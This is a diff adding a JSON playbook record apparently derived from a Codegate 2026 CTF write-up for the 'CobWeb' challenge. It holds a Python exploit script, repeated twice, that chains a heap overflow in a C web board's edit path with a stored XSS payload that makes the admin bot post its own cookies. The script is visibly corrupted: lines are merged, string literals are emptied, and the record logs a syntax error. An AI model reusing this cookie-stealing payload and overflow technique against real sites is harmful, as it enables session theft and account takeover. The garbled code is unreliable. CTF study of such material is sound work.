@@ -1,0 +1,168 @@
+{
+  "id": "cloudtronusa-codegate2026-writeups-04891fade6d3",
+  "technique_id": "TECH-EAEB70782B4DB579",
+  "name": "web/CobWeb",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "general",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "This challenge is a custom web board written in C. The service flow is: 1. Connect to the launcher on 9883. 2. The launcher prints a per-instance app port like http://localhost:39404. 3. Connect to that printed port on the same host and interact with the board. The whole solve is a chain of: reverse the binary enough to understand auth, post rendering, and report behavior find a memory corruption bug in the edit path use it to turn our post into an admin-owned post put HTML/JS into that admin-owned post so the report bot executes it make the bot create a new post containing its cookies read the flag from /board",
+  "concept": "This challenge is a custom web board written in C. The service flow is: 1. Connect to the launcher on 9883. 2. The launcher prints a per-instance app port like http://localhost:39404. 3. Connect to that printed port on the same host and interact with the board. The whole solve is a chain of: reverse the binary enough to understand auth, post rendering, and report behavior find a memory corruption bug in the edit path use it to turn our post into an admin-owned post put HTML/JS into that admin-owned post so the report bot executes it make the bot create a new post containing its cookies read the flag from /board",
+  "objective": "Reproduce the documented solution for web/CobWeb and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Final Solve",
+    "Final Solve (command 2)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "CloudTronUSA/codegate2026-writeups",
+    "url": "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/pwn/cobweb.md",
+    "author": "CloudTronUSA",
+    "license": "not stated",
+    "path": "pwn/cobweb.md",
+    "commit": "03a808133c21b217d4b56d02616ff70ae5d966ab",
+    "retrieved_at": "2026-11-26T17:26:21.811336+00:00",
+    "content_sha256": "365fedd3daf662b80a7e5439e7dbddc5dac22025f211f8530dc008d7ffa34bd1",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "8fea341022ef63ea57a46a869953d1a70dd1d71f50fd8fc8126dbf9680808650",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: SyntaxError: unmatched ')' (<step-1>, line 119)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/pwn/cobweb.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/CloudTronUSA/codegate2026-writeups/blob/03a808133c21b217d4b56d02616ff70ae5d966ab/pwn/cobweb.md"
+  ],
+  "source_repository": "CloudTronUSA/codegate2026-writeups",
+  "author": "CloudTronUSA",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:26:21.811391+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "web/CobWeb",
+      "general",
+      "Unknown"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport argparse\nimport random\nimport re\nimport socket\nimport string\nimport sys\nimport time\nfrom typing import Dict, Optional, Tuple\n\nFLAG_RE = re.compile(r\"(?:flag|codegate2026)\\{[^}]+\\}\")\nPORT_RE = re.compile(rb\"http://localhost:(\\d+)\")\n\ndef escape_html_len(text: str) -> int:\n    total = 0\n    for ch in text:\n        if ch == \"&\":\n            total += 5\n        elif ch == \"\":\n            total += 4\n        elif ch == \"'\":\n            total += 5\n        elif ch == '\"':\n            total += 6\n        else:\n            total += 1\n    return total\n\ndef build_overflow_content(post_id: int) -> str:\n    payload_decoded = (\n        \"\"\n        \"onload=_=>{t.value=document.cookie;f.submit()}\"\n    )\n    payload_raw = payload_decoded\n\n    for a_count in range(0, 16):\n        for q_count in range(0, 5000):\n            decoded = payload_decoded + (\"A\" * a_count) + ('\"' * q_count) + '\"'\n            if escape_html_len(decoded) == 0x6000:\n                return payload_raw + (\"A\" * a_count) + ('\"' * q_count) + '\"'\n    raise RuntimeError(\"failed to build overflow content\")\n\ndef recv_until_timeout(sock: socket.socket, timeout: float = 1.0) -> bytes:\n    sock.settimeout(timeout)\n    chunks = []\n    while True:\n        try:\n            chunk = sock.recv(4096)\n        except socket.timeout:\n            break\n        if not chunk:\n            break\n        chunks.append(chunk)\n    return b\"\".join(chunks)\n\ndef launch_instance(host: str, port: int = 9883) -> Tuple[socket.socket, int]:\n    sock = socket.create_connection((host, port), timeout=5)\n    sock.settimeout(5)\n    data = b\"\"\n    deadline = time.time() + 5\n    while time.time()  str:\n    tail = \"\".join(random.choice(string.ascii_lowercase + string.digits) for _ in range(8))\n    return prefix + tail\n\ndef parse_http_response(response: bytes) -> Tuple[int, Dict[str, str], bytes]:\n    head, _, body = response.partition(b\"\\r\\n\\r\\n\")\n    status_line = head.split(b\"\\r\\n\", 1)[0]\n    match = re.search(rb\"HTTP/\\d\\.\\d (\\d+)\", status_line)\n    if not match:\n        raise RuntimeError(f\"invalid response: {status_line!r}\")\n\n    headers: Dict[str, str] = {}\n    for line in head.split(b\"\\r\\n\")[1:]:\n        if b\":\" not in line:\n            continue\n        key, value = line.split(b\":\", 1)\n        headers[key.decode(\"latin-1\").strip().lower()] = value.decode(\"latin-1\").strip()\n    return int(match.group(1)), headers, body\n\ndef http_request(\n    host: str,\n    port: int,\n    method: str,\n    path: str,\n    body: bytes = b\"\",\n    cookie: Optional[str] = None,\n) -> Tuple[int, Dict[str, str], bytes]:\n    headers = [\n        f\"{method} {path} HTTP/1.1\",\n        f\"Host: {host}:{port}\",\n        \"User-Agent: exploit\",\n        \"Connection: close\",\n    ]\n    if body:\n        headers.extend(\n            [\n                \"Content-Type: application/x-www-form-urlencoded\",\n                f\"Content-Length: {len(body)}\",\n            ]\n        )\n    if cookie:\n        headers.append(f\"Cookie: {cookie}\")\n\n    request = (\"\\r\\n\".join(headers) + \"\\r\\n\\r\\n\").encode() + body\n    sock = socket.create_connection((host, port), timeout=5)\n    sock.sendall(request)\n    response = recv_until_timeout(sock, timeout=2.0)\n    sock.close()\n    return parse_http_response(response)\n\ndef extract_session_cookie(headers: Dict[str, str]) -> Optional[str]:\n    set_cookie = headers.get(\"set-cookie\")\n    if not set_cookie:\n        return None\n    return set_cookie.split(\";\", 1)[0]\n\ndef register_and_login(host: str, port: int) -> Tuple[str, str, str]:\n    username = random_cred(\"u\")\n    password = <REDACTED_SECRET>\"p\")\n\n    status, _, _ = http_request(\n        host, port, \"POST\", \"/register\", f\"username={username}&password=<REDACTED_SECRET>\".encode()\n    )\n    if status != 302:\n        raise RuntimeError(f\"register failed: {status}\")\n\n    status, headers, body = http_request(\n        host, port, \"POST\", \"/login\", f\"username={username}&password=<REDACTED_SECRET>\".encode()\n    )\n    session_cookie = extract_session_cookie(headers)\n    if status != 302 or not session_cookie:\n        raise RuntimeError(f\"login failed: {status} {body[:200]!r}\")\n    return username, password, session_cookie\n\ndef create_post(host: str, port: int, cookie: str, title: str, content: str) -> int:\n    status, headers, body = http_request(\n        host, port, \"POST\", \"/post/new\", f\"title={title}&content={content}\".encode(), cookie=cookie\n    )\n    if status != 302:\n        raise RuntimeError(f\"create post failed: {status} {body[:200]!r}\")\n    location = headers.",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py --host {target_ip} --poll-seconds 20 --verbose",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "final-solve",
+      "phase": "exploitation",
+      "title": "Final Solve",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport argparse\nimport random\nimport re\nimport socket\nimport string\nimport sys\nimport time\nfrom typing import Dict, Optional, Tuple\n\nFLAG_RE = re.compile(r\"(?:flag|codegate2026)\\{[^}]+\\}\")\nPORT_RE = re.compile(rb\"http://localhost:(\\d+)\")\n\ndef escape_html_len(text: str) -> int:\n    total = 0\n    for ch in text:\n        if ch == \"&\":\n            total += 5\n        elif ch == \"\":\n            total += 4\n        elif ch == \"'\":\n            total += 5\n        elif ch == '\"':\n            total += 6\n        else:\n            total += 1\n    return total\n\ndef build_overflow_content(post_id: int) -> str:\n    payload_decoded = (\n        \"\"\n        \"onload=_=>{t.value=document.cookie;f.submit()}\"\n    )\n    payload_raw = payload_decoded\n\n    for a_count in range(0, 16):\n        for q_count in range(0, 5000):\n            decoded = payload_decoded + (\"A\" * a_count) + ('\"' * q_count) + '\"'\n            if escape_html_len(decoded) == 0x6000:\n                return payload_raw + (\"A\" * a_count) + ('\"' * q_count) + '\"'\n    raise RuntimeError(\"failed to build overflow content\")\n\ndef recv_until_timeout(sock: socket.socket, timeout: float = 1.0) -> bytes:\n    sock.settimeout(timeout)\n    chunks = []\n    while True:\n        try:\n            chunk = sock.recv(4096)\n        except socket.timeout:\n            break\n        if not chunk:\n            break\n        chunks.append(chunk)\n    return b\"\".join(chunks)\n\ndef launch_instance(host: str, port: int = 9883) -> Tuple[socket.socket, int]:\n    sock = socket.create_connection((host, port), timeout=5)\n    sock.settimeout(5)\n    data = b\"\"\n    deadline = time.time() + 5\n    while time.time()  str:\n    tail = \"\".join(random.choice(string.ascii_lowercase + string.digits) for _ in range(8))\n    return prefix + tail\n\ndef parse_http_response(response: bytes) -> Tuple[int, Dict[str, str], bytes]:\n    head, _, body = response.partition(b\"\\r\\n\\r\\n\")\n    status_line = head.split(b\"\\r\\n\", 1)[0]\n    match = re.search(rb\"HTTP/\\d\\.\\d (\\d+)\", status_line)\n    if not match:\n        raise RuntimeError(f\"invalid response: {status_line!r}\")\n\n    headers: Dict[str, str] = {}\n    for line in head.split(b\"\\r\\n\")[1:]:\n        if b\":\" not in line:\n            continue\n        key, value = line.split(b\":\", 1)\n        headers[key.decode(\"latin-1\").strip().lower()] = value.decode(\"latin-1\").strip()\n    return int(match.group(1)), headers, body\n\ndef http_request(\n    host: str,\n    port: int,\n    method: str,\n    path: str,\n    body: bytes = b\"\",\n    cookie: Optional[str] = None,\n) -> Tuple[int, Dict[str, str], bytes]:\n    headers = [\n        f\"{method} {path} HTTP/1.1\",\n        f\"Host: {host}:{port}\",\n        \"User-Agent: exploit\",\n        \"Connection: close\",\n    ]\n    if body:\n        headers.extend(\n            [\n                \"Content-Type: application/x-www-form-urlencoded\",\n                f\"Content-Length: {len(body)}\",\n            ]\n        )\n    if cookie:\n        headers.append(f\"Cookie: {cookie}\")\n\n    request = (\"\\r\\n\".join(headers) + \"\\r\\n\\r\\n\").encode() + body\n    sock = socket.create_connection((host, port), timeout=5)\n    sock.sendall(request)\n    response = recv_until_timeout(sock, timeout=2.0)\n    sock.close()\n    return parse_http_response(response)\n\ndef extract_session_cookie(headers: Dict[str, str]) -> Optional[str]:\n    set_cookie = headers.get(\"set-cookie\")\n    if not set_cookie:\n        return None\n    return set_cookie.split(\";\", 1)[0]\n\ndef register_and_login(host: str, port: int) -> Tuple[str, str, str]:\n    username = random_cred(\"u\")\n    password = <REDACTED_SECRET>\"p\")\n\n    status, _, _ = http_request(\n        host, port, \"POST\", \"/register\", f\"username={username}&password=<REDACTED_SECRET>\".encode()\n    )\n    if status != 302:\n        raise RuntimeError(f\"register failed: {status}\")\n\n    status, headers, body = http_request(\n        host, port, \"POST\", \"/login\", f\"username={username}&password=<REDACTED_SECRET>\".encode()\n    )\n    session_cookie = extract_session_cookie(headers)\n    if status != 302 or not session_cookie:\n        raise RuntimeError(f\"login failed: {status} {body[:200]!r}\")\n    return username, password, session_cookie\n\ndef create_post(host: str, port: int, cookie: str, title: str, content: str) -> int:\n    status, headers, body = http_request(\n        host, port, \"POST\", \"/post/new\", f\"title={title}&content={content}\".encode(), cookie=cookie\n    )\n    if status != 302:\n        raise RuntimeError(f\"create post failed: {status} {body[:200]!r}\")\n    location = headers.",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "final-solve-command-2",
+      "phase": "exploitation",
+      "title": "Final Solve (command 2)",
+      "action": "Run it:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py --host {target_ip} --poll-seconds 20 --verbose",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "strings",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:26:22.582286+00:00",
+  "updated_at": "2026-11-26T17:26:22.582300+00:00"
+}
